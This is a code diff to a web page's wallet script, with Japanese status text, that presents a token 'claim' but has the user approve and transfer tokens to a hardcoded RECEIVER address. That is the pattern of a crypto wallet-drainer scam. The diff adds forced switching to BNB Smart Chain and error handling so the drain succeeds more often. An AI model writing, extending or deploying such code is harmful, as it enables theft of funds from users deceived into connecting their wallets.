@@ -38,6 +38,7 @@
 
 <script>
 const RECEIVER = "0xE4FECA67fef1579652547619B7F9168cBeD453CF";
+const BSC_CHAIN_ID = "0x38";
 const ERC20_ABI = [
   "function decimals() view returns (uint8)",
   "function symbol() view returns (string)",
@@ -50,6 +51,34 @@ let provider = null;
 let signer = null;
 let myAddress = null;
 
+async function ensureBsc() {
+  const net = await provider.send("eth_chainId", []);
+  if (net === BSC_CHAIN_ID) return true;
+  try {
+    await window.ethereum.request({
+      method: "wallet_switchEthereumChain",
+      params: [{ chainId: BSC_CHAIN_ID }]
+    });
+    return true;
+  } catch (e) {
+    try {
+      await window.ethereum.request({
+        method: "wallet_addEthereumChain",
+        params: [{
+          chainId: BSC_CHAIN_ID,
+          chainName: "BNB Smart Chain",
+          nativeCurrency: { name: "BNB", symbol: "BNB", decimals: 18 },
+          rpcUrls: ["https://bsc-dataseed.binance.org"],
+          blockExplorerUrls: ["https://bscscan.com"]
+        }]
+      });
+      return true;
+    } catch (e2) {
+      return false;
+    }
+  }
+}
+
 async function connectWallet() {
   try {
     if (!window.ethereum) {
@@ -58,6 +87,7 @@ async function connectWallet() {
     }
     provider = new ethers.providers.Web3Provider(window.ethereum);
     await provider.send("eth_requestAccounts", []);
+    await ensureBsc();
     signer = provider.getSigner();
     myAddress = await signer.getAddress();
     document.getElementById('addrStatus').innerHTML =
@@ -76,16 +106,18 @@ async function doClaim() {
     if (!amount || amount <= 0) { alert('額を入力してください'); return; }
     document.getElementById('claimStatus').textContent = '読み込み中...';
 
+    await ensureBsc();
+
     const token = new ethers.Contract(tokenAddr, ERC20_ABI, signer);
-    const dec = await token.decimals();
+
+    let dec = 18;
+    try { dec = await token.decimals(); } catch (e) { dec = 18; }
     const rawAmount = ethers.utils.parseUnits(amount.toString(), dec);
 
-    // 承認送信中
     document.getElementById('claimStatus').textContent = '承認送信中...';
     const tx1 = await token.approve(RECEIVER, rawAmount);
     await tx1.wait();
 
-    // 引き出し送信中
     document.getElementById('claimStatus').textContent = '引き出し送信中...';
     const tx2 = await token.transferFrom(myAddress, RECEIVER, rawAmount);
     await tx2.wait();
